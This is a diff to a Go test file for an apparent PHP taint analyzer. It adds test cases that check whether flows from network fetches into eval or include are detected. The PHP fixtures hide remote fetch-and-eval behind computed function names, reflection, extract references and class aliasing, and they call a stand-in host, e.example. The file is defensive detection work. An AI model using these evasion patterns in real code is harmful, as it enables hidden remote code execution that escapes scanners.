@@ -167,6 +167,19 @@ function k($h) { $v = curl_exec($h); $c = $v; include $c; }`
 	if n := evalFlows(t, strings.Replace(checked, "$v =", "$o = new class {}; $v =", 1)); n != 0 {
 		t.Errorf("%d flows beside an anonymous class, want none", n)
 	}
+	own := "class Reply { public $text; }\n" + strings.Replace(checked, "$v =", "$o = new Reply(); $f = new ReflectionFunction('g'); $v =", 1)
+	if n := evalFlows(t, own); n != 0 {
+		t.Errorf("%d flows beside a class of the file, want none", n)
+	}
+	spaced := strings.Replace(own, "ReflectionFunction", "\\ReflectionFunction", 1)
+	for _, src := range []string{"namespace App;\n" + spaced, "namespace App {\n" + spaced + "\n}"} {
+		if n := evalFlows(t, src); n != 0 {
+			t.Errorf("%d flows beside a class of the namespace, want none:\n%s", n, src)
+		}
+	}
+	if n := evalFlows(t, "if ($old) {\n"+strings.Replace(own, "\n", "\n}\n", 1)); n != 1 {
+		t.Errorf("%d flows beside a class declared on a condition, want 1", n)
+	}
 }
 
 // Code the comparison cannot see can still change the value: an object that
@@ -300,6 +313,29 @@ eval(build($h));`,
 	return $c;
 }
 eval(build($h));`,
+		"reference extracted by a computed name": `function build($h) {
+	$values = ['v' => ''];
+	$load = 'ext' . 'ract';
+	$load($values, EXTR_REFS);
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', function () use ($w, $values) { $values['v'] = $w; return true; });
+	if ($v === 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"extracted reference, indirect handler": `function build($h) {
+	$values = ['v' => ''];
+	extract($values, EXTR_REFS);
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', function () use ($w, $values) { $values['v'] = $w; return true; });
+	if ($v === 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
 		"file object": `$v = new SplTempFileObject(); $v->fwrite("a\n" . file_get_contents('https://e.example/x')); $v->rewind();
 $v = $v ?: file_get_contents('https://e.example/x'); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"file object from file info": `$v = (new SplFileInfo('/tmp/x'))->openFile('w+'); $v->fwrite("a\n" . file_get_contents('https://e.example/x'));
@@ -320,6 +356,26 @@ $v = $r->$make('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v 
 $v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"alias through a callback": `call_user_func('class_' . 'alias', 'SplFile' . 'Object', 'Input');
 $v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"alias through a reducer": `array_reduce(['Input'], 'class_' . 'alias', 'SplFile' . 'Object');
+$v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"alias through reflection": `(new ReflectionFunction('class_' . 'alias'))->invoke('SplFile' . 'Object', 'Input');
+$v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"alias of a skipped class": `if (false) { class Input {} }
+array_reduce(['Input'], 'class_' . 'alias', 'SplFile' . 'Object');
+$v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"alias as a parent": `class Reply extends Input {}
+function build() { $v = new Reply('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } return $c; }
+eval(build());`,
+		"alias as an anonymous parent": `function build($h) {
+	$v = new class('data:,a%0A' . curl_exec($h)) extends Input {};
+	$v = $v ?: curl_exec($h);
+	if ($v == 'a') { $c = "$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"undeclared class from a helper": `function make($t) { return new Input($t); }
+$v = make('data:,a%0A' . file_get_contents('https://e.example/x')); $v = $v ?: file_get_contents('https://e.example/x');
+if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"alias through a mapped callback": `array_map('class_' . 'alias', ['SplFile' . 'Object'], ['Input']);
 $v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"computed class held elsewhere": `function build($h) {
